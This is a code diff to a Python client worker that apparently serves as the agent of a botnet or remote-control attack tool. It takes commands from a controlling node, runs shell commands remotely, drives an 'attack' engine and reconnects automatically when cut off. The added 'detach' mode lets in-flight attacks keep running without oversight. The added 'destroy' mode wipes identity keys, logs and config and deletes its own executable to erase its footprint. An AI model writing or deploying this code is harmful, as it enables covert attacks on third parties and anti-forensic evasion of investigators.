@@ -14,6 +14,10 @@ Command dispatch (correlated via the envelope ``id``):
 * ``exec``    → run a shell command + RESPONSE{result: {stdout, code}}.
 * ``payload`` → ``sysinfo`` / ``sleep`` / ``echo`` + RESPONSE.
 * ``ping``    → PONG.
+* ``shutdown`` / ``detach`` / ``destroy`` → per-client lifecycle: graceful
+  exit; standalone idle (no reconnect — in-flight attacks finish); or
+  disconnect + wipe the data footprint (and the packaged executable). The
+  GOODBYE reason matches; see :meth:`ClientWorker.run`.
 
 Self-healing: exponential backoff + jitter on disconnect; ``REDIRECT``
 reconnects to a listed node; ``client_id`` is re-registered on every
@@ -24,7 +28,9 @@ from __future__ import annotations
 
 import asyncio
 import os
+import pathlib
 import random
+import shutil
 import socket
 import threading
 import time
@@ -83,6 +89,8 @@ class ClientWorker:
         base_reconnect_s: float = 1.0,
         max_reconnect_s: float = 30.0,
         logger=None,
+        data_dir: Optional[pathlib.Path] = None,
+        self_path: Optional[str] = None,
     ):
         self._engine = engine
         self._client_id = client_id
@@ -93,6 +101,15 @@ class ClientWorker:
         self._base_reconnect = float(base_reconnect_s)
         self._max_reconnect = float(max_reconnect_s)
         self._logger = logger or get_logger("client.worker")
+        #: ``data_dir`` + ``self_path``: the ``destroy`` teardown targets
+        #: (main.py passes them; ``None`` ⇒ nothing to wipe — the worker
+        #: used standalone, e.g. in tests).
+        self._data_dir = data_dir
+        self._self_path = self_path
+        #: Exit reason set by the shutdown/detach/destroy commands; the
+        #: run() finally turns it into the GOODBYE reason, and the
+        #: post-loop behaviour follows it (idle standalone / wipe + exit).
+        self._exit_reason: Optional[str] = None
         self._stop = asyncio.Event()
         self._conn: Optional[Connection] = None
         self._redirect: list[tuple[str, int]] = []
@@ -115,7 +132,14 @@ class ClientWorker:
         self._stop.set()
 
     async def run(self) -> None:
-        """Connect loop: handshake → register → serve → (backoff) reconnect."""
+        """Connect loop: handshake → register → serve → (backoff) reconnect.
+
+        Exit modes — each says its GOODBYE reason on the way out:
+        ``shutdown`` (request_stop, graceful), ``detach`` (then idle
+        standalone until request_stop — no reconnect), ``destroy`` (then
+        wipe the data footprint and exit). ``detach``/``destroy`` skip the
+        reconnect backoff entirely.
+        """
         self._stop = asyncio.Event()
         attempt = 0
         while not self._stop.is_set():
@@ -153,17 +177,25 @@ class ClientWorker:
             except Exception as exc:  # defensive — the serve loop is robust
                 self._logger.debug(f"serve loop error: {exc!r}")
             finally:
-                if self._stop.is_set():
+                reason = self._exit_reason or (
+                    "shutdown" if self._stop.is_set() else None)
+                if reason:
                     self._safe_send(
                         conn,
                         envelope(
                             MsgType.GOODBYE,
-                            {"reason": "shutdown", "client_id": self._client_id},
+                            {"reason": reason,
+                             "client_id": self._client_id},
                         ),
                     )
                 conn.close()
                 self._conn = None
-            if self._stop.is_set():
+            if self._exit_reason == "detach":
+                # Standalone: no reconnect — idle while engine tasks finish
+                # any in-flight attack; ends only via request_stop.
+                await self._idle_detached()
+                break
+            if self._exit_reason is not None or self._stop.is_set():
                 break
             attempt += 1
             delay = self._backoff_delay(attempt)
@@ -171,6 +203,8 @@ class ClientWorker:
                 f"node connection lost — reconnect {attempt} in {delay:.1f}s"
             )
             await self._sleep_or_stop(delay)
+        if self._exit_reason == "destroy":
+            self._teardown_destroy()
         self._logger.info("client stopped")
 
     def _connect(self, host: str, port: int) -> Connection:
@@ -210,6 +244,35 @@ class ClientWorker:
             await asyncio.wait_for(self._stop.wait(), timeout=delay)
         except asyncio.TimeoutError:
             pass
+
+    async def _idle_detached(self) -> None:
+        """Standalone idle loop (after ``detach``): keep the event loop
+        alive — engine tasks finish any in-flight attack on their own —
+        until request_stop ends the process. Telemetry pushes tolerate the
+        dead connection (``_safe_send`` drops them; a final RESPONSE that
+        lands while detached is held in ``_pending_responses``, never
+        flushed — nothing is tracked any more)."""
+        self._logger.info(
+            "detached — standalone (no node); in-flight attacks finish "
+            "on their own"
+        )
+        while not self._stop.is_set():
+            await self._sleep_or_stop(0.5)
+
+    def _teardown_destroy(self) -> None:
+        """``destroy``: wipe this client's footprint — the data dir
+        (identity keys, trust, config, log, pid) and, for packaged builds,
+        the executable itself (best-effort: Windows marks a running exe for
+        pending delete; source-tree runs keep the data dir only). The next
+        run regenerates a fresh identity/config."""
+        self._logger.info("destroy — wiping data footprint")
+        if self._data_dir is not None:
+            shutil.rmtree(self._data_dir, ignore_errors=True)
+        if self._self_path:
+            try:
+                os.remove(self._self_path)
+            except OSError:
+                pass
 
     # -- serve loop ------------------------------------------------------------ #
     async def _serve(self, conn: Connection) -> None:
@@ -267,6 +330,30 @@ class ClientWorker:
                         "client_id": self._client_id,
                     },
                 )
+            elif kind == "shutdown":
+                self._respond(
+                    conn, env.get("id"),
+                    {"kind": "shutdown", "status": "ok",
+                     "client_id": self._client_id},
+                )
+                self.request_stop()  # the existing graceful-exit path
+            elif kind == "detach":
+                self._respond(
+                    conn, env.get("id"),
+                    {"kind": "detach", "status": "ok",
+                     "client_id": self._client_id},
+                )
+                self._exit_reason = "detach"
+                return True  # close → GOODBYE "detach" → idle standalone
+            elif kind == "destroy":
+                self._respond(
+                    conn, env.get("id"),
+                    {"kind": "destroy", "status": "ok",
+                     "client_id": self._client_id},
+                )
+                self._engine.stop_all()  # decisive — in-flight attacks die
+                self._exit_reason = "destroy"
+                return True  # close → GOODBYE "destroy" → exit + wipe
             elif kind == "exec":
                 self._spawn(self._cmd_exec(conn, env, body))
             elif kind == "payload":
